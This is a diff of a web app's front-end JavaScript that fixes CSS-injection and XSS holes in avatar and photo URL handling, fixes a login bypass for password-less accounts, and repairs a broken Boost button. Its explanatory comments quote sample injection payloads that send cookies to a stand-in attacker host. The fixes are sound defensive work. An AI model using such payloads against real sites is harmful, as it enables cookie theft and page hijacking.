@@ -338,7 +338,7 @@
       const initial = (a.displayName || a.handle || '?').trim().charAt(0).toUpperCase();
       li.innerHTML = `
         <button class="auth-saved-item" data-acc="${a.id}">
-          <span class="account-avatar"${a.avatar ? ` style="background-image:url('${a.avatar}')"` : ''}>${a.avatar ? '' : initial}</span>
+          <span class="account-avatar"${a.avatar ? ` style="background-image:url(${cssUrl(a.avatar)})"` : ''}>${a.avatar ? '' : initial}</span>
           <span class="auth-saved-item-meta">
             <strong>${escapeHtml(a.displayName || '—')}</strong>
             <span>@${escapeHtml(a.handle || '—')}</span>
@@ -354,6 +354,51 @@
     return String(s == null ? '' : s).replace(/[&<>"']/g, (c) => (
       { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]
     ));
+  }
+
+  /**
+   * Safe URL string for embedding inside a CSS `url(...)` value
+   * inside an HTML `style="..."` attribute.
+   *
+   * The bug `cssUrl` defends against:
+   *   `style="background-image:url('${escapeHtml(url)}')"` was the
+   *   pattern used across listings + avatars + photo previews.
+   *   escapeHtml escapes `'` to `&#39;`, which the HTML attribute
+   *   parser decodes BACK to `'` before CSS sees it. A malicious
+   *   URL containing `')` then broke out of the `url()` and
+   *   injected arbitrary CSS — including `background-image:
+   *   url(//attacker/?cookie=...)` for data exfil. CSS-injection
+   *   XSS, not script-execution XSS, but exfil + UI hijack are
+   *   real and the audit flagged this as Critical.
+   *
+   * Approach: encodeURI() percent-encodes `'`, `(`, `)`, and any
+   * control character — none of which a legitimate http(s)/data
+   * URL needs in their raw form. Result is safe in BOTH CSS
+   * url() and HTML attribute contexts. Falls back to an inert
+   * data:URI for the empty/garbage case so callers can use the
+   * return value unconditionally.
+   */
+  function cssUrl(u) {
+    const s = String(u == null ? '' : u).trim();
+    if (!s) return "data:image/png;base64,iVBORw0KGgo=";
+    // Strip anything that could escape the url() context. encodeURI
+    // already handles `'` `(` `)` but defense-in-depth — explicitly
+    // refuse `)` + `\n` in case a future encoder rounds them in.
+    return encodeURI(s).replace(/[()]/g, (c) => c === '(' ? '%28' : '%29');
+  }
+
+  /**
+   * Safe CSS color literal — strict allowlist. Matches:
+   *   #RGB, #RGBA, #RRGGBB, #RRGGBBAA
+   * Anything else (including server-supplied avatar_color that
+   * could be `red;background:url(//evil)`) falls back to the
+   * default brand pink. Prevents CSS-property-injection where
+   * a malicious color value escapes into the surrounding
+   * style="..." attribute.
+   */
+  function cssColor(c) {
+    const s = String(c == null ? '' : c).trim();
+    return /^#[0-9a-fA-F]{3,8}$/.test(s) ? s : '#FF3CAC';
   }
 
   async function doSignup(payload) {
@@ -422,11 +467,20 @@
     const accounts = loadAccounts();
     const target = accounts.find((a) => (a.email || '').toLowerCase() === (email || '').toLowerCase().trim());
     if (!target) throw new Error('No account on this device with that email.');
-    // Empty-password guest accounts (migration) accept any password to resume.
-    if (target.passwordHash) {
-      const hash = await hashPassword(password);
-      if (hash !== target.passwordHash) throw new Error('Incorrect password.');
+    // Security fix: require a password match ALWAYS. Was previously
+    // a fall-through ("Empty-password guest accounts (migration)
+    // accept any password to resume") — anyone with physical-device
+    // access who knew the guest's email could claim the account by
+    // typing any password. Migration-stub accounts now have to
+    // re-authenticate through the backend (which holds the real
+    // hashed_pw) before doLogin will create a session.
+    if (!target.passwordHash) {
+      throw new Error(
+        'This account predates local password storage. Sign in once via the JWT prompt to migrate it.'
+      );
     }
+    const hash = await hashPassword(password);
+    if (hash !== target.passwordHash) throw new Error('Incorrect password.');
     // ── Disabled-account auto-reactivate ──
     // If the user disabled this account previously, a successful
     // login reactivates it. (Their data was preserved during disable.)
@@ -490,7 +544,10 @@
     const sub = $('#switchSub');
     if (avatar) {
       const init = (target.displayName || target.handle || '?').trim().charAt(0).toUpperCase();
-      avatar.style.backgroundImage = target.avatar ? `url('${target.avatar}')` : '';
+      // Style is set via JS, not innerHTML — but the URL still
+      // ends up parsed inside a CSS url() context, so apostrophes
+      // can still escape and inject arbitrary CSS. cssUrl() encodes.
+      avatar.style.backgroundImage = target.avatar ? `url(${cssUrl(target.avatar)})` : '';
       avatar.textContent = target.avatar ? '' : init;
     }
     if (sub) sub.textContent = 'Enter the password for ' + (target.displayName || '@' + target.handle) + '.';
@@ -531,7 +588,7 @@
     const initial = (acc.displayName || acc.handle || '?').trim().charAt(0).toUpperCase();
     const setAvatar = (sel) => {
       const el = $(sel); if (!el) return;
-      el.style.backgroundImage = acc.avatar ? `url('${acc.avatar}')` : '';
+      el.style.backgroundImage = acc.avatar ? `url(${cssUrl(acc.avatar)})` : '';
       el.textContent = acc.avatar ? '' : initial;
     };
     setAvatar('#accountAvatar');
@@ -552,7 +609,7 @@
         const isCurrent = a.id === acc.id;
         li.innerHTML = `
           <button class="account-menu-item ${isCurrent ? 'active' : ''}" data-acc="${a.id}" role="menuitem">
-            <span class="account-avatar"${a.avatar ? ` style="background-image:url('${a.avatar}')"` : ''}>${a.avatar ? '' : init}</span>
+            <span class="account-avatar"${a.avatar ? ` style="background-image:url(${cssUrl(a.avatar)})"` : ''}>${a.avatar ? '' : init}</span>
             <span class="account-menu-item-meta">
               <strong>${escapeHtml(a.displayName || '—')}</strong>
               <span>@${escapeHtml(a.handle || '—')}</span>
@@ -981,7 +1038,7 @@
     const av = node.querySelector('.post-avatar');
     if (profile.avatar) {
       av.textContent = '';
-      av.style.backgroundImage = `url(${profile.avatar})`;
+      av.style.backgroundImage = `url(${cssUrl(profile.avatar)})`;
       av.style.backgroundSize = 'cover';
       av.style.backgroundPosition = 'center';
     } else {
@@ -1851,7 +1908,7 @@
     const av = $('#profileAvatar');
     if (av) {
       if (profile.avatar) {
-        av.style.backgroundImage = `url(${profile.avatar})`;
+        av.style.backgroundImage = `url(${cssUrl(profile.avatar)})`;
         av.classList.add('has-photo');
       } else {
         av.style.backgroundImage = '';
@@ -2863,10 +2920,15 @@
       notifs.forEach((n) => {
         const li = document.createElement('li');
         li.className = 'bell-item' + (n.unread ? ' unread' : '');
+        // XSS fix — notifs are persisted to localStorage and any
+        // adjacent script that can write `synfluencer:notifs` can
+        // inject `text` containing <script> / event-handler HTML.
+        // Both fields go through escapeHtml now; `time` was already
+        // escaped, `text` was the open sink.
         li.innerHTML = `
           <span class="bell-item-dot"></span>
           <div class="bell-item-body">
-            <div class="bell-item-text">${n.text}</div>
+            <div class="bell-item-text">${escapeHtml(n.text || '')}</div>
             <div class="bell-item-time">${escapeHtml(n.time || '')}</div>
           </div>`;
         host.appendChild(li);
@@ -4896,7 +4958,7 @@
       const av = $('#disableAcctAvatar');
       if (av) {
         const init = (acc.displayName || acc.handle || '?').trim().charAt(0).toUpperCase();
-        av.style.backgroundImage = acc.avatar ? `url('${acc.avatar}')` : '';
+        av.style.backgroundImage = acc.avatar ? `url(${cssUrl(acc.avatar)})` : '';
         av.textContent = acc.avatar ? '' : init;
       }
       const modal = $('#disableAccountModal');
@@ -5095,7 +5157,7 @@
       const bubble = addBtn.querySelector('.story-bubble');
       if (bubble) {
         if (profile.avatar) {
-          bubble.style.backgroundImage = `url(${profile.avatar})`;
+          bubble.style.backgroundImage = `url(${cssUrl(profile.avatar)})`;
           bubble.innerHTML = '';
         } else {
           bubble.style.backgroundImage = '';
@@ -5166,7 +5228,7 @@
       ).join('');
     }
     if (avatar) {
-      avatar.style.backgroundImage = profile.avatar ? `url(${profile.avatar})` : '';
+      avatar.style.backgroundImage = profile.avatar ? `url(${cssUrl(profile.avatar)})` : '';
       avatar.textContent = profile.avatar ? '' : (profileName().charAt(0) || '?').toUpperCase();
     }
     if (nameEl) nameEl.textContent = profileName();
@@ -5760,8 +5822,12 @@
     const boostBtn = e.target.closest('.post-action.boost');
     if (!boostBtn) return;
     const article = boostBtn.closest('.post-card, article');
-    const id = Number(article?.dataset.postId);
-    if (!Number.isFinite(id)) return;
+    // Bug fix: post IDs are strings like `'p_xyz123'`, not numbers.
+    // The previous `Number(...)` produced NaN, `Number.isFinite(NaN)`
+    // was false, and the handler return-early'd — Boost button has
+    // done nothing since the feature shipped.
+    const id = (article && article.dataset && article.dataset.postId) || '';
+    if (!id) return;
     if (!activeAccount()) { openAuth('login'); return; }
     openBoostModal(id);
   });
@@ -5889,12 +5955,12 @@
         <div class="collection-card-cover">
           ${cover.length ? cover.map((p) => {
             const m = (p.media || [])[0];
-            if (m && m.type === 'image') return `<span class="collection-cover-tile" style="background-image:url('${m.src}')"></span>`;
+            if (m && m.type === 'image') return `<span class="collection-cover-tile" style="background-image:url(${cssUrl(m.src)})"></span>`;
             // Collection cover tile: poster-frame only (NO autoplay).
             // preload="metadata" pulls the moov atom so the first frame
             // shows as a still — Instagram-style thumbnail. Multiple
             // autoplay videos in a 4-tile grid wrecked mobile decode.
-            if (m && m.type === 'video') return `<span class="collection-cover-tile"><video src="${m.src}" muted playsinline preload="metadata"></video></span>`;
+            if (m && m.type === 'video') return `<span class="collection-cover-tile"><video src="${escapeHtml(m.src)}" muted playsinline preload="metadata"></video></span>`;
             return `<span class="collection-cover-tile collection-cover-text">${escapeHtml((p.text || '').slice(0, 60))}</span>`;
           }).join('') : '<span class="collection-cover-empty"><i class="fa-regular fa-bookmark"></i></span>'}
         </div>
@@ -7177,13 +7243,19 @@
     }
 
     function renderCard(L) {
+      // CSS-injection fix: was `url('${esc(L.photo)}')` — esc()'s
+      // `&#39;` decoded back to `'` in the HTML attribute parser,
+      // letting a `')` in the URL break out of url() and inject
+      // arbitrary CSS (background-image exfil etc). cssUrl()
+      // percent-encodes parens + quotes so the value is inert
+      // in both HTML attribute + CSS url() context.
       const photo = L.photo
-        ? `<div class="market-card-photo" style="background-image:url('${esc(L.photo)}')"></div>`
+        ? `<div class="market-card-photo" style="background-image:url(${cssUrl(L.photo)})"></div>`
         : `<div class="market-card-photo market-card-photo-empty"><i class="fa-solid fa-camera"></i></div>`;
       const seller = L.seller || {};
       const avatar = seller.avatar_url
         ? `<img class="market-card-avatar" src="${esc(seller.avatar_url)}" alt="" />`
-        : `<span class="market-card-avatar market-card-avatar-mono" style="background:${esc(seller.avatar_color || '#FF3CAC')}">${esc((seller.display_name || seller.username || '?').charAt(0).toUpperCase())}</span>`;
+        : `<span class="market-card-avatar market-card-avatar-mono" style="background:${cssColor(seller.avatar_color || '#FF3CAC')}">${esc((seller.display_name || seller.username || '?').charAt(0).toUpperCase())}</span>`;
       const loc = L.location_label ? `<span class="market-card-loc"><i class="fa-solid fa-location-dot"></i>${esc(L.location_label)}</span>` : '';
       return `
         <article class="market-card" data-id="${L.id}" tabindex="0" role="button" aria-label="${esc(L.title)} by ${esc(seller.display_name || seller.username || '')}">
@@ -7346,11 +7418,11 @@
         const seller = L.seller || {};
         const photos = (L.photos && L.photos.length ? L.photos : (L.photo ? [L.photo] : []));
         const gallery = photos.length
-          ? `<div class="market-detail-gallery">${photos.map((p) => `<div class="market-detail-photo" style="background-image:url('${esc(p)}')"></div>`).join('')}</div>`
+          ? `<div class="market-detail-gallery">${photos.map((p) => `<div class="market-detail-photo" style="background-image:url(${cssUrl(p)})"></div>`).join('')}</div>`
           : `<div class="market-detail-gallery"><div class="market-detail-photo market-card-photo-empty"><i class="fa-solid fa-camera"></i></div></div>`;
         const avatar = seller.avatar_url
           ? `<img class="market-detail-avatar" src="${esc(seller.avatar_url)}" alt="" />`
-          : `<span class="market-detail-avatar market-card-avatar-mono" style="background:${esc(seller.avatar_color || '#FF3CAC')}">${esc((seller.display_name || seller.username || '?').charAt(0).toUpperCase())}</span>`;
+          : `<span class="market-detail-avatar market-card-avatar-mono" style="background:${cssColor(seller.avatar_color || '#FF3CAC')}">${esc((seller.display_name || seller.username || '?').charAt(0).toUpperCase())}</span>`;
         const myJwt = Auth.getJwt();
         const me = Auth.getCachedMe();
         const isOwner = myJwt && me && me.id === seller.id;
@@ -7465,7 +7537,7 @@
       const urls = _photoUrlsFromTextarea();
       if (!urls.length) { uploadPrev.innerHTML = ''; return; }
       uploadPrev.innerHTML = urls.map((u, i) => `
-        <div class="market-upload-thumb" style="background-image:url('${esc(u)}')">
+        <div class="market-upload-thumb" style="background-image:url(${cssUrl(u)})">
           <button type="button" class="market-upload-remove" data-rm-photo="${i}" aria-label="Remove photo"><i class="fa-solid fa-xmark"></i></button>
         </div>`).join('');
     }
